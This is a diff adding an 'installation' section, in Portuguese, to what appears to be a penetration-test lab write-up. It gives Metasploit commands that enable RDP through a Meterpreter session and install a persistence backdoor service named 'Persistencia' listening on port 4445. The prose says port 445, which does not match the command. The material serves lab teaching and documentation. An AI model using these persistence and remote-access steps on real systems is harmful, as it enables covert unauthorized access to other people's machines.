@@ -160,6 +160,67 @@ Acesso o Shell
 
 ![Exp](evidence/ex4.png)
 
+# INSTALAÇÃO
+
+Fase responsavel por instalar mecanismos para acesso posteriores
+
+Vamos Habilitar um RDP e colocar um Persistence Service (Backdoor)
+
+Habilitando um RDP (Remote Desktop Protocol) na maquina através da sessão aberta com o Meterpreter
+
+```bash
+use post/windows/manage/enable_rdp
+show options
+sessions
+set session 2
+show options
+run
+```
+
+Opções
+
+![Inst](evidence/i1.png)
+
+Sessão aberta do Meterpreter que vamos utilizar
+
+![Inst](evidence/i2.png)
+
+Instalado o RDP.
+
+![Inst](evidence/i3.png)
+
+-----
+
+Instalando um serviço de Backdoor na porta 445 com o Persistence Service para conexões futuras.
+
+```bash
+use exploit/windows/local/persistence_service
+show options
+set session 2
+set service_description ServicoPersistencia
+set service_name Persistencia
+set remote_exe_name svcpst.exe
+show options
+set lport 4445
+show options
+run
+```
+
+Opções do persistence_service.
+
+![Inst](evidence/i4.png)
+
+Instalado o serviço.
+
+![Inst](evidence/i5.png)
+
+Serviço rodando na maquina alvo
+
+![Inst](evidence/i6.png)
+
+
+
+
 
 
 
